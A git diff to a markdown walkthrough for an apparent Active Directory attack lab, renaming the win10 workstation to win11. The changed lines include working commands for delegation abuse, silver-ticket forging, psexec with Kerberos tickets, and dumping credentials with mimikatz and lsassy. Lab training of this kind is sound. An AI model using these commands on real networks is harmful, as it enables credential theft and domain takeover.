@@ -41,15 +41,13 @@ Blue team: the [Detection Map](#detection-map) points each attack to the evidenc
 | dc01 | 172.28.128.21 | Windows Server 2022 | Domain Controller |
 | db01 | 172.28.128.23 | Windows Server 2022 | SQL Server *(simulated)* |
 | ca01-esc | 172.28.128.25 | Windows Server 2022 | AD CS |
-| win10 | 172.28.128.30 | Windows 10 | Domain workstation |
-| win11 (optional) | 172.28.128.31 | Windows 11 | Domain workstation |
+| win11 | 172.28.128.30 | Windows 11 | Domain workstation |
 | llm01 | 172.28.128.60 | Ubuntu 22.04 | LLM platform |
 | linux01 | 172.28.128.72 | Ubuntu 22.04 | Linux domain member |
 | print01 | 172.28.128.73 | Windows Server 2022 | Print Server |
 | cloud-pentest | 172.28.128.80 | Ubuntu 22.04 | LocalStack AWS simulation |
 
-> This guide uses `win10` (`.30`). With `LAB_WINDOWS=11`, use `win11` (`.31`) instead.
-> Windows 11 asks for SMB signing by default, so SMB relay against it can fail.
+> Windows 11 asks for SMB signing by default, so SMB relay against the workstation can fail.
 
 > **Note:** `db01` is a simulated target — a domain-joined Windows Server 2022
 > host with product-like config files and weak settings for post-exploitation
@@ -212,7 +210,7 @@ sudo nmap -sU -p 53,137,138,161,389,445 172.28.128.0/24 -oN ~/lab/recon/udp.txt
 
 ### Expected Output
 
-Running hosts include `.10` (kali), `.15` (juice-shop), `.21` (dc01), `.23` (db01), `.25` (ca01-esc), `.30` (win10), `.60` (llm01), `.72` (linux01), `.73` (print01), and `.80` (cloud-pentest).
+Running hosts include `.10` (kali), `.15` (juice-shop), `.21` (dc01), `.23` (db01), `.25` (ca01-esc), `.30` (win11), `.60` (llm01), `.72` (linux01), `.73` (print01), and `.80` (cloud-pentest).
 
 ### SMB Reconnaissance
 
@@ -583,18 +581,18 @@ getPAC.py \
 
 rbcd.py \
   -f 'EVILPC$' \
-  -t WIN10 \
+  -t WIN11 \
   -dc-ip 172.28.128.21 \
   lab.local/vagrant:Vagrant123!
 
 getST.py \
-  -spn cifs/WIN10.lab.local \
+  -spn cifs/WIN11.lab.local \
   -impersonate administrator \
   -dc-ip 172.28.128.21 \
   lab.local/'EVILPC$':EvilPass123!
 
 export KRB5CCNAME=administrator.ccache
-psexec.py -k -no-pass administrator@WIN10.lab.local
+psexec.py -k -no-pass administrator@WIN11.lab.local
 ```
 
 ### LLMNR / NBT-NS Poisoning
@@ -721,18 +719,18 @@ secretsdump.py -k -no-pass administrator@dc01.lab.local
 ### Silver Ticket
 
 ```bash
-grep 'WIN10\$' ~/lab/loot/dcsync.hashes
+grep 'WIN11\$' ~/lab/loot/dcsync.hashes
 
 ticketer.py \
-  -nthash <WIN10_MACHINE_NTHASH> \
+  -nthash <WIN11_MACHINE_NTHASH> \
   -domain-sid <DOMAIN_SID> \
   -domain lab.local \
-  -spn cifs/WIN10.lab.local \
+  -spn cifs/WIN11.lab.local \
   -user-id 500 \
   administrator
 
 export KRB5CCNAME=administrator.ccache
-psexec.py -k -no-pass administrator@WIN10.lab.local
+psexec.py -k -no-pass administrator@WIN11.lab.local
 ```
 
 ---
@@ -941,7 +939,7 @@ C:\\Windows\\Temp\\m.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
 nxc smb 172.28.128.30 \
   -u vagrant -p Vagrant123! \
   -M lsassy \
-  -o ~/lab/loot/lsassy_win10.txt
+  -o ~/lab/loot/lsassy_win11.txt
 ```
 
 ### Linux Credential Hunting
@@ -1000,7 +998,7 @@ aws --endpoint-url=http://172.28.128.80:4566 iam attach-user-policy \
 ```bash
 cd labs/security/active-directory/base
 
-vagrant destroy win10 -f && vagrant up win10
+vagrant destroy win11 -f && vagrant up win11
 vagrant destroy -f && vagrant up
 ```
 
